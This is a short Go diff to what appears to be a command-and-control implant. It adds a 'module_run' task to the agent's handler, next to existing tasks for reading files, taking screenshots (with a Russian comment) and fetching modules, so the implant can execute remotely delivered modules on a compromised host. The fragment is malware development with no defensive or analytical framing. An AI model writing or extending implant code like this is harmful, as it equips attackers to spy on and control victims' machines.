@@ -370,6 +370,8 @@ func (a *Agent) handle(t *c2.Task) {
 		payload, herr = readFile(arg)
 	case "screenshot":
 		payload, herr = "screenshot", error(nil) // части шлёт sendShot
+	case "module_run":
+		payload, herr = modmgr.act(a.client, a.id, t.Args)
 	case "module":
 		payload, herr = modmgr.fetch(a.client, a.id, t.Args)
 		if m, ok := payload.(map[string]any); ok {
